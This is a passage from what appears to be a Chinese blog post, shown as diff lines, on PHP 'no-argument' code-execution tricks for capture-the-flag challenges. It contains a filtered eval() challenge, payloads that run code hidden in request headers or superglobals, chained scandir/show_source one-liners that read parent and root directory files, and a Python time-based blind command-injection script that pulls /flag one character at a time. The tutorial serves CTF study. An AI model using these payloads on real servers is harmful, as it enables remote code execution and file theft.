+<p class="wp-block-paragraph">但是注意这个函数是在<strong>Apache环境</strong>下才能使用的</p>
+<pre class="wp-block-preformatted">&lt;?php<br/>var_dump(getallheaders());<br/>?&gt;<br/>//array(16) { 'Content-Length' =&gt; string(1) "0" 'Cookie' =&gt; string(819) "Phpstorm-63ee4202=753fefce-8eea-4446-b084-751a89f79651; sensorsdata2015jssdkcross=%7B%22distinct_id%22%3A%22195ae365fb226e-08f83440e53dbc-26011d51-1821369-195ae365fb3e8b%22%2C%22first_id%22%3A%22%22%2C%22props%22%3A%7B%22%24latest_traffic_source_type%22%3A%22url%E7%9A%84domain%E8%A7%A3%E6%9E%90%E5%A4%B1%E8%B4%A5%22%2C%22%24latest_search_keyword%22%3A%22url%E7%9A%84domain%E8%A7%A3%E6%9E%90%E5%A4%B1%E8%B4%A5%22%2C%22%24latest_referrer%22%3A%22url%E7%9A%84domain%E8%A7%A3%E6%9E%90%E5%A4%B1%E8%B4%A5%22%7D%2C%22i"... 'Accept-Language' =&gt; string(14) "zh-CN,zh;q=0.9" 'Accept-Encoding' =&gt; string(23) "gzip, deflate, br, zstd" 'Sec-Fetch-Dest' =&gt; string(8) "document" 'Sec-Fetch-User' =&gt; string(2) "?1" 'Sec-Fetch-Mode' =&gt; string(8) "navigate" 'Sec-Fetch-Site' =&gt; string(4) "none" 'Accept' =&gt; string(135) "text/html,application/xhtml+xml,application/xml;q=0.9,image/avif,image/webp,image/apng,*/*;q=0.8,application/signed-exchange;v=b3;q=0.7" 'User-Agent' =&gt; string(111) "Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/135.0.0.0 Safari/537.36" 'Upgrade-Insecure-Requests' =&gt; string(1) "1" 'Sec-Ch-Ua-Platform' =&gt; string(9) ""Windows"" 'Sec-Ch-Ua-Mobile' =&gt; string(2) "?0" 'Sec-Ch-Ua' =&gt; string(64) ""Google Chrome";v="135", "Not-A.Brand";v="8", "Chromium";v="135"" 'Host' =&gt; string(15) "localhost:63342" 'Content-Type' =&gt; string(0) "" }</pre>
+<p class="wp-block-paragraph">这样就可以利用这个函数，让我们在头部写入恶意代码</p>
+<p class="wp-block-paragraph">正好拿tgctf的题目来当示例：</p>
+<pre class="wp-block-preformatted"> &lt;?php<br/><br/><br/>$cmd=$_GET['cmd'];<br/><br/>if(!preg_match("/0|1|[3-9]|\~|\`|\@|\#|\\$|\%|\^|\&amp;|\*|\（|\）|\-|\=|\+|\{|\[|\]|\}|\:|\'|\"|\,|\&lt;|\.|\&gt;|\/|\?|\\\\/i", $cmd)){<br/>        eval($cmd);<br/>}<br/>else{<br/>    die('hacker！！！');<br/>}<br/><br/>highlight_file(__FILE__);</pre>
+<pre class="wp-block-preformatted">?cmd=var_dump(getallheaders);<br/>?cmd=eval(reset(getallheaders()));<br/>然后请求头里选第一个就可以实现命令执行了，但是要注意服务器可能自身存在迭代逻辑与往常不同</pre>
+<p class="wp-block-paragraph">发现会有两个eval，我的理解是，如果只有一个就只会执行<code>reset(getallheaders());</code>，获得其返回值但是没有执行其返回值，这样在获取返回值后能再此执行</p>
+<pre class="wp-block-preformatted">结合数组操作的函数使用<br/>end() - 将内部指针指向数组中的最后一个元素，并输出<br/>next() - 将内部指针指向数组中的下一个元素，并输出<br/>prev() - 将内部指针指向数组中的上一个元素，并输出<br/>reset() - 将内部指针指向数组中的第一个元素，并输出<br/>each() - 返回当前元素的键名和键值，并将内部指针向前移动<br/>current() -输出数组中的当前元素的值</pre>
+<p class="wp-block-paragraph">其中要注意，有时候使用getallheaders()时，服务器本身可能对头信息有自己的迭代逻辑，不会按照返回的数组逻辑进行遍历的，这点要注意，所以就需要自行测试，同时服务器还可能存在对请求头信息数量有限制，比如有些限制数量就是八，一旦超过八个就会什么都不回显，这个我亲自测试过，当时给ai都问烂了都没用，还得是自己测试</p>
+<h2 class="wp-block-heading">get_defined_vars()</h2>
+<p class="wp-block-paragraph"><code>get_defined_vars()</code>：返回由所有已定义变量所组成的数组</p>
+<p class="wp-block-paragraph">此函数返回多维数组。包含调用 <strong>get_defined_vars()</strong> 作用域内所有已定义的变量、环境变量、服务器变量、用户定义变量列表</p>
+<p class="wp-block-paragraph">此函数没有参数，返回值是所有变量的多维数组</p>
+<pre class="wp-block-preformatted">&lt;?php<br/><br/>print_r(array_keys(get_defined_vars()));<br/><br/>?&gt;<br/><br/>*Array<br/>(<br/>    [0] =&gt; _GET<br/>    [1] =&gt; _POST<br/>    [2] =&gt; _COOKIE<br/>    [3] =&gt; _FILES<br/>    [4] =&gt; argv<br/>    [5] =&gt; argc<br/>    [6] =&gt; _ENV<br/>    [7] =&gt; _REQUEST<br/>    [8] =&gt; _SERVER<br/>)*</pre>
+<p class="wp-block-paragraph">他可以返回超级全局变量数组，利用这些我们就可以构造恶意代码</p>
+<pre class="wp-block-preformatted">?cmd=var_dump(get_definded_vars());&amp;sun=phpinfo();<br/>?cmd=eval(current(get_definded_vars()));&amp;sun=phpindo();</pre>
+<p class="wp-block-paragraph">根据过滤甄别就可以了，POST和Cookie同理</p>
+<h2 class="wp-block-heading">scandir()</h2>
+<p class="wp-block-paragraph">结合其他函数一起使用</p>
+<pre class="wp-block-preformatted">scandir()  //函数返回指定目录中的文件和目录的数组。<br/>localeconv()   //返回一包含本地数字及货币格式信息的数组。<br/>current()     //返回数组中的单元，默认取第一个值。<br/>pos是current的别名<br/>getcwd()      //取得当前工作目录<br/>dirname()     //函数返回路径中的目录部分。<br/>array_flip()  //交换数组中的键和值，成功时返回交换后的数组<br/>array_rand()  //从数组中随机取出一个或多个单元<br/>//array_flip()和array_rand()配合使用可随机返回当前目录下的文件名<br/>//dirname(chdir(dirname()))配合切换文件路径<br/>//current(localeconv())表示.</pre>
+<p class="wp-block-paragraph">使用方法：</p>
+<pre class="wp-block-preformatted">print_r(scandir(dirname(getcwd()))); //查看上一级目录的文件<br/>print_r(scandir(next(scandir(getcwd()))));  //查看上一级目录的文件<br/>show_source(array_rand(array_flip(scandir(dirname(chdir(dirname(getcwd()))))))); //读取上级目录文件<br/>show_source(array_rand(array_flip(scandir(chr(ord(hebrevc(crypt(chdir(next(scandir(getcwd())))))))))));//读取上级目录文件<br/>show_source(array_rand(array_flip(scandir(chr(ord(hebrevc(crypt(chdir(next(scandir(chr(ord(hebrevc(crypt(phpversion())))))))))))))));//读取上级目录文件<br/>show_source(array_rand(array_flip(scandir(chr(current(localtime(time(chdir(next(scandir(current(localeconv()))))))))))));//这个得爆破，不然手动要刷新很久，如果文件是正数或倒数第一个第二个最好不过了，直接定位<br/>print_r(scandir(chr(ord(strrev(crypt(serialize(array())))))));  //查看和读取根目录文件<br/>if(chdir(chr(ord(strrev(crypt(serialize(array())))))))print_r(scandir(getcwd()));  //查看和读取根目录文件</pre>
+<h2 class="wp-block-heading">其他</h2>
+<p class="wp-block-paragraph">目录操作：</p>
+<ul class="wp-block-list">
+<li><strong>getchwd()</strong> ：函数返回当前工作目录</li>
+<li><strong>scandir()</strong> ：函数返回指定目录中的文件和目录的数组</li>
+<li><strong>dirname()</strong> ：函数返回路径中的目录部分</li>
+<li><strong>chdir()</strong> ：函数改变当前的目录</li>
+</ul>
+<pre class="wp-block-preformatted">import requests<br/>import string<br/>import time<br/>url = 'http://127.0.0.1/1.php?c='<br/>dic = string.printable[:-6]<br/>flag = ''<br/>for i in range(1, 50):<br/> judge = 0<br/> for j in dic:<br/> now = f'{url}a=$(cat /flag | head -1 | cut -b {i});if [ $a = {j}<br/>];then sleep 2;fi'<br/> start = time.time()<br/> r = requests.get(now)<br/> end = time.time()<br/> if int(end) - int(start) &gt; 1:<br/> judge = 1<br/> flag += j<br/> print(flag)<br/> break<br/> if judge == 0:<br/> break<br/>print(flag)</pre>
+
